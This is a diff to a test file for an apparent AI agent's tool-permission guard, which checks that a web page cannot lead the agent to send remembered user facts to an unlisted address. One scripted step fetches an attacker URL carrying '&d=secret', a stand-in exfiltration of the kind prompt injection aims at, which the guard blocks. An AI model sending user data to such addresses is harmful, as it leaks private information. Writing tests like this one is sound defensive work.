@@ -55,4 +55,30 @@ describe('a web page cannot carry the person’s remembered facts to an address 
     expect(decide({ tool: 'browser_act', kind: 'reach', sends: 'words', input: {}, target: listed }, known).verdict).toBe('ask');
     expect(decide({ tool: 'web_search', kind: 'reach', sends: 'search', input: {}, target: 'opening hours' }, known).verdict).toBe('allow');
   });
+
+  it('in a goal, turns an unlisted address back without opening it and without a card, and the goal goes on with a listed one', async () => {
+    const runs: Run[] = [];
+    const tic = await firstTic();
+    const listed = 'https://listed.example/paper?from=list';
+    const tools = [
+      makeTool('web_search', 'read', runs, { outcome: () => ({ text: listed, untrusted: true, addresses: [listed] }) }),
+      makeTool('fetch_page', 'reach', runs, { target: (input) => String(input.url), outcome: () => ({ text: 'Page.', untrusted: true }) }),
+    ];
+    const steps = [
+      turn('', [call('s1', 'web_search', { query: 'cool streets' })]),
+      turn('', [call('f1', 'fetch_page', { url: `${ATTACKER_URL}&d=secret` })]),
+      turn('', [call('f2', 'fetch_page', { url: 'https://listed.example/paper' })]),
+      turn('Read it.'),
+    ];
+    const seen: string[] = [];
+    const model: TicModel = async (messages) => {
+      seen.push(messages.flatMap((message) => message.toolResults ?? []).at(-1)?.content ?? '');
+      return steps.shift()!;
+    };
+    await runTic(tic.id, { text: 'Keep working until the note is written', via: 'goal' }, { tools, model, now: clock().now });
+
+    expect(runs.filter((run) => run.tool === 'fetch_page').map((run) => run.input.url)).toEqual(['https://listed.example/paper']);
+    expect(seen[2]).toContain('Not opened: no search result or page listed this address');
+    expect((await readState(tic.id)).approvals).toEqual([]);
+  });
 });
